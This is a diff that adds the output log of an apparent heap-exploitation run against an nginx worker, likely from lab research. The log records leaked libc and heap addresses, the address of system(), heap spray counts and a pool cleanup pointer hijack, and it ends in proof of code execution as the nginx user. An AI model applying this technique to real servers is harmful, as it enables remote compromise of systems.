@@ -1,0 +1,23 @@
+[*] worker=2748252 heap=0x5605c1a3f000-0x5605c1ad0000 libc=0x7a750dfd9000 system=0x7a750e01c2c0 cmd_ptr=0x5605c1a66680
+[0.10] warmup+leak done len(args)=2100
+leak[1729]=0x7a750f7222e0 leak[1489]=0x5605c1a66618 libc_base-lr=-0x17492e0 hr-heap_lo=0x27618
+[*] runtime yyyy=0x6078 target=7860 (block 0x5605c1b30000, 68 cands, pred_cv=0x5605c1b3de30)
+[0.73] a partial sent urilen=6170
+[4.29] parked; sprays=8 postv=24 empties=10 fills=6
+[4.54] a completed
+worker host pid: 2748252
+heap range: 5605c1a3f000-5605c1b54000 (size 0x115000)
+dumped 1134592 bytes to /root/phase10_tx/c7lab/heapdump_v5r.bin
+== inline analysis ==
+S find: 0xfc040
+S=0xfc040 H0=0xfc030 esc_end=0xfe0b0 off_from_S=0x2070 tail=7860b3c10556000080acb3c105560000
+cmd holder off: 0x27680
+tiled runs: [('0x88650', 167), ('0x8be90', 167), ('0x8f6d0', 167), ('0x92f10', 167), ('0x96750', 167), ('0x99f90', 167), ('0x9d9e0', 167), ('0xa5e80', 167), ('0xa98d0', 167), ('0xad320', 167), ('0xb0d70', 167), ('0xb47c0', 167), ('0xb8210', 167), ('0xbbc60', 167), ('0xbf6b0', 167), ('0xc3100', 167), ('0xc6b50', 167), ('0xca5a0', 167), ('0xcdff0', 167), ('0xd1a40', 167), ('0xd5490', 167), ('0xd8ee0', 167), ('0xdc930', 167), ('0xe0380', 167), ('0xe3dd0', 167), ('0xe7820', 167), ('0xeb270', 167), ('0xeecc0', 167), ('0xf2710', 167), ('0xf6160', 167), ('0xf9bb0', 167), ('0x1000b0', 167)]
+v pool chunk=0xfe060 pool=0xfe070 last=0x2542322542322542 end=0x4232254232254232 next=0x3225423225423225 max=0x4232254232254232 cleanup=0x5605c1b36078 large=0x4232254232254232
+v cleanup field off=0xfe0b0 value=0x5605c1b36078 (rel 0xf7078) T=field-S=0x2070
+cleanup block abs=0x5605c1b30000 rel=0xf1000
+candidates in block: 68 ['0x5605c1b32130', '0x5605c1b32148', '0x5605c1b32160', '0x5605c1b32178', '0x5605c1b32238', '0x5605c1b32250', '0x5605c1b32268', '0x5605c1b32430']
+chosen yyyy=0x6078 target_hex=7860
+[5.65] v closed
+PROOF: -rw-r--r-- 1 nginx nginx 48 Dec 18 02:53 /tmp/rce_proof
+uid=999(nginx) gid=998(nginx) groups=998(nginx)
